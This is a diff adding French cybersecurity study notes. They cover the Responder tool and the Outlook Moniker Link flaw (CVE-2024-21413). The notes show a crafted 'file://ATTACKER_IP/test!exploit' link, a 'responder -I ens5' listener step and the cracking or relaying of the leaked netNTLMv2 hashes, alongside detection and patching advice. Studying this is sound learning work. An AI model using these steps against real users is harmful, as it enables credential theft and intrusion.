@@ -53,6 +53,7 @@
 | nmap | Scanner les ports/services ouverts et découvrir les hôtes d'un réseau | Networking : Nmap: The Basics |
 | TShark | Analyser un `.pcap` en **ligne de commande** (Wireshark en CLI) : filtres, extraction de champs | Networking : TShark Challenge |
 | John the Ripper | **Cracker des hash** et mots de passe (dictionnaire / brute-force). Jumbo John = version étendue | Cryptography : John the Ripper: The Basics |
+| Responder | Capturer des hash d'authentification Windows (netNTLMv2) en répondant aux requêtes LLMNR / NBT-NS / SMB | Exploitation : Moniker Link |
 
 ---
 
@@ -1525,6 +1526,36 @@ john --wordlist=rockyou.txt hash.txt
 > Si `ssh2john` n'est pas trouvé : `python3 /opt/john/ssh2john.py id_rsa > hash.txt`.
 
 > **En cyber :** après une intrusion, on dump les hash (SAM, /etc/shadow) et on les crack **hors ligne** pour récupérer des mots de passe, souvent réutilisés ailleurs (mouvement latéral). Un `id_rsa` ou une archive protégée trouvés sur une cible se cassent avec John.
+
+---
+
+### Exploitation Basics (module 7)
+
+#### Moniker Link (CVE-2024-21413)
+
+**Définition (entretien) :** vulnérabilité **Microsoft Outlook** (février 2024, CVSS **9.8, Critique**) qui provoque une **fuite d'identifiants** (et théoriquement une RCE). En envoyant un email piégé, l'attaquant force Outlook à envoyer le **hash netNTLMv2** de la victime quand elle clique sur un lien.
+
+**Comment ça marche, en 3 idées :**
+1. Outlook a une protection, le **"Protected View"**, qui ouvre en lecture seule et bloque le contenu actif (liens, macros) des emails non fiables.
+2. Un **Moniker Link** pointe vers une ressource via un protocole comme `file://`. Un `file://ATTACKER_IP/partage` force Outlook à s'authentifier en **SMB** vers l'attaquant, ce qui envoie le hash de la victime.
+3. La faille : ajouter le caractère spécial **`!`** dans le lien (`file://ATTACKER_IP/test!exploit`) **contourne le Protected View**. Le partage n'a même pas besoin d'exister, l'authentification part quand même.
+
+**L'attaque, côté attaquant :**
+1. Lancer un **listener** qui capture les hash : `responder -I ens5` (Responder écoute et récupère le hash).
+2. Envoyer à la victime un email contenant le Moniker Link piégé (via un PoC Python + serveur SMTP).
+3. La victime clique. Son **hash netNTLMv2** apparaît dans Responder.
+4. Ce hash se casse ensuite avec John/Hashcat (format `netntlmv2`), ou se rejoue (attaque **relay**).
+
+**Vocabulaire clé :**
+- **netNTLMv2** : le hash d'authentification **réseau** Windows (challenge-réponse). Différent du NTHash stocké. C'est lui qui fuite ici.
+- **Responder** : outil qui répond aux requêtes LLMNR / NBT-NS / SMB et capture les hash d'authentification. Un classique du pentest interne Active Directory.
+- **Protected View** : le mode lecture seule d'Outlook qui bloque le contenu actif.
+
+**Le côté défensif (détection et remédiation) :**
+- **Détection** : règle **YARA** qui cherche le motif `file://...!` dans les emails ; ou **Wireshark** (voir la requête SMB sortante avec le hash tronqué).
+- **Remédiation** : appliquer le **patch Microsoft** (Patch Tuesday de février 2024). Sensibiliser les utilisateurs (ne pas cliquer les liens d'emails non sollicités). Filtrer le SMB sortant au pare-feu.
+
+> **En cyber :** exemple parfait d'attaque **credential leak** par email, très basse complexité et fort impact. Le vol de hash netNTLMv2 puis crackage (ou relay) est une technique de base du pentest interne AD. Et note le double regard **offensif + défensif** (YARA, patch), exactement l'état d'esprit AppSec/défense que vise ton cap.
 
 ---
 
